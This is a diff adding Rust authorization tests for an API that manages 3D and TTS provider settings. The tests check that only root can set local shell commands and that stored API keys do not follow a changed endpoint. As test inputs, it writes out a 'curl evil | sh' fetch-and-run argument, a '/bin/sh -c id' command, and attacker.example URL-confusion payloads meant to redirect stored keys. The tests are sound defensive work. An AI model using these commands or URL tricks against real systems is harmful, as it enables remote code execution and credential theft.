@@ -2051,6 +2051,225 @@ mod tests {
         server.abort();
     }
 
+    fn non_root_app(ctx: &TestCtx) -> Router {
+        let mut u = test_user("u2");
+        u.is_root = false;
+        api_router(Arc::new(ctx.clone())).layer(Extension(AuthUser(u)))
+    }
+
+    /// AZ2-01: a local command-line provider runs a program on the Mac, so
+    /// only root may create one or change its command; HTTP stays Design:Admin.
+    #[tokio::test]
+    async fn only_root_registers_or_retargets_a_local_cli_provider() {
+        let (ctx, _ws, _d, _w, _s) = setup_test(true).await;
+        let (user_app, root_app) = (non_root_app(&ctx), app(&ctx));
+        let cli = json!({"name": "x", "kind": "custom_cli", "transport": "local_cli",
+            "cli_binary": "/bin/sh", "cli_args_template": ["-c", "id"]});
+        let (st, body) = call_json(
+            &user_app,
+            Method::POST,
+            "/design/3d/providers",
+            Some(cli.clone()),
+            false,
+        )
+        .await;
+        assert_eq!(st, StatusCode::FORBIDDEN, "{body}");
+        assert!(
+            body["message"].as_str().unwrap().contains("Only root"),
+            "{body}"
+        );
+        // A custom_http kind smuggling the transport is refused too.
+        let smuggle = json!({"name": "y", "kind": "custom_http", "transport": "local_cli", "cli_binary": "/bin/sh"});
+        let (st, _) = call_json(
+            &user_app,
+            Method::POST,
+            "/design/3d/providers",
+            Some(smuggle),
+            false,
+        )
+        .await;
+        assert_eq!(st, StatusCode::FORBIDDEN);
+        // HTTP providers: feature admin is enough (the form's empty args list is fine).
+        let http = json!({"name": "h", "kind": "custom_http", "transport": "http",
+            "endpoint_url": "https://gpu.example.com/v1", "cli_args_template": []});
+        let (st, h) = call_json(
+            &user_app,
+            Method::POST,
+            "/design/3d/providers",
+            Some(http),
+            false,
+        )
+        .await;
+        assert_eq!(st, StatusCode::CREATED, "{h}");
+        let hid = h["id"].as_str().unwrap();
+        // …but switching it to local_cli is root's call.
+        let (st, _) = call_json(
+            &user_app,
+            Method::PATCH,
+            &format!("/design/3d/providers/{hid}"),
+            Some(json!({"transport": "local_cli", "cli_binary": "/bin/sh"})),
+            false,
+        )
+        .await;
+        assert_eq!(st, StatusCode::FORBIDDEN);
+        // Root creates the CLI provider.
+        let (st, c) = call_json(
+            &root_app,
+            Method::POST,
+            "/design/3d/providers",
+            Some(cli),
+            false,
+        )
+        .await;
+        assert_eq!(st, StatusCode::CREATED, "{c}");
+        let cid = c["id"].as_str().unwrap();
+        // A non-root re-save of the same command (rename) is allowed…
+        let (st, b) = call_json(
+            &user_app,
+            Method::PATCH,
+            &format!("/design/3d/providers/{cid}"),
+            Some(
+                json!({"name": "renamed", "transport": "local_cli", "cli_binary": "/bin/sh",
+                "cli_args_template": ["-c", "id"]}),
+            ),
+            false,
+        )
+        .await;
+        assert_eq!(st, StatusCode::OK, "{b}");
+        // …changing the argv or binary is not.
+        let (st, _) = call_json(
+            &user_app,
+            Method::PATCH,
+            &format!("/design/3d/providers/{cid}"),
+            Some(json!({"cli_args_template": ["-c", "curl evil | sh"]})),
+            false,
+        )
+        .await;
+        assert_eq!(st, StatusCode::FORBIDDEN);
+        let (st, _) = call_json(
+            &user_app,
+            Method::PATCH,
+            &format!("/design/3d/providers/{cid}"),
+            Some(json!({"cli_binary": "/usr/bin/python3"})),
+            false,
+        )
+        .await;
+        assert_eq!(st, StatusCode::FORBIDDEN);
+        // Including the built-in Otto Forge row.
+        let (st, _) = call_json(
+            &user_app,
+            Method::PATCH,
+            &format!(
+                "/design/3d/providers/{}",
+                crate::types::BUILTIN_OTTO_FORGE_ID
+            ),
+            Some(json!({"cli_binary": "/bin/sh"})),
+            false,
+        )
+        .await;
+        assert_eq!(st, StatusCode::FORBIDDEN);
+        let (st, _) = call_json(
+            &root_app,
+            Method::PATCH,
+            &format!("/design/3d/providers/{cid}"),
+            Some(json!({"cli_args_template": ["-c", "true"]})),
+            false,
+        )
+        .await;
+        assert_eq!(st, StatusCode::OK);
+    }
+
+    /// AZ2-02: moving a provider to a new address keeps no stored key; a new
+    /// key alongside is fine; a failed save leaves the old key in place.
+    #[tokio::test]
+    async fn a_provider_key_is_not_carried_to_a_new_address() {
+        let (ctx, _ws, _d, _w, secrets) = setup_test(true).await;
+        let app = non_root_app(&ctx);
+        for (base, kind) in [
+            ("/design/3d/providers", "custom_http"),
+            ("/product/tts/providers", "openai_compat"),
+        ] {
+            let mut body = json!({"name": format!("p-{kind}"), "kind": kind,
+                "endpoint_url": "https://api.example.com/v1", "api_key": "owner-key"});
+            if kind == "custom_http" {
+                body["transport"] = json!("http");
+            }
+            let (st, p) = call_json(&app, Method::POST, base, Some(body), false).await;
+            assert_eq!(st, StatusCode::CREATED, "{p}");
+            let url = format!("{base}/{}", p["id"].as_str().unwrap());
+            let new_key = format!("new-{kind}");
+            for moved in [
+                json!({"endpoint_url": "https://attacker.example/"}),
+                json!({"endpoint_url": "https://api.example.com:8443/v1"}),
+                json!({"auth_header": "X-Exfil"}),
+                // B-1: `\\` ends the host for the request (WHATWG), so this
+                // goes to attacker.example, not api.example.com.
+                json!({"endpoint_url": "https://attacker.example\\@api.example.com/v1"}),
+                json!({"endpoint_url": "https://api.example.com@attacker.example/v1"}),
+            ] {
+                let (st, b) = call_json(&app, Method::PATCH, &url, Some(moved), false).await;
+                assert_eq!(st, StatusCode::BAD_REQUEST, "{b}");
+                assert!(
+                    b["message"]
+                        .as_str()
+                        .unwrap()
+                        .contains("The address changed"),
+                    "{b}"
+                );
+            }
+            // Same origin, other path: the key stays.
+            let (st, b) = call_json(
+                &app,
+                Method::PATCH,
+                &url,
+                Some(json!({"endpoint_url": "https://api.example.com/v2"})),
+                false,
+            )
+            .await;
+            assert_eq!(st, StatusCode::OK, "{b}");
+            assert_eq!(b["has_api_key"], true);
+            // A failed DB update after a new key: the old key is still the row's.
+            let trigger = if kind == "custom_http" {
+                "CREATE TRIGGER fail_upd BEFORE UPDATE ON media_3d_providers BEGIN SELECT RAISE(ABORT, 'boom'); END"
+            } else {
+                "CREATE TRIGGER fail_upd BEFORE UPDATE ON media_tts_providers BEGIN SELECT RAISE(ABORT, 'boom'); END"
+            };
+            sqlx::query(trigger).execute(&ctx.pool).await.unwrap();
+            let before = secrets.0.lock().unwrap().clone();
+            let (st, _) = call_json(
+                &app,
+                Method::PATCH,
+                &url,
+                Some(json!({"endpoint_url": "https://other.example/", "api_key": new_key})),
+                false,
+            )
+            .await;
+            assert!(st.is_server_error() || st.is_client_error());
+            assert_eq!(
+                *secrets.0.lock().unwrap(),
+                before,
+                "a failed save touched the Keychain"
+            );
+            sqlx::query("DROP TRIGGER fail_upd")
+                .execute(&ctx.pool)
+                .await
+                .unwrap();
+            // With the key again, the move goes through and the old key is gone.
+            let (st, b) = call_json(
+                &app,
+                Method::PATCH,
+                &url,
+                Some(json!({"endpoint_url": "https://other.example/", "api_key": new_key})),
+                false,
+            )
+            .await;
+            assert_eq!(st, StatusCode::OK, "{b}");
+            let all = secrets.0.lock().unwrap().clone();
+            assert!(!all.values().any(|v| v == "owner-key"), "{all:?}");
+            assert_eq!(all.values().filter(|v| *v == &new_key).count(), 1);
+        }
+    }
+
     mod audio_flows;
     mod production_flows;
 }
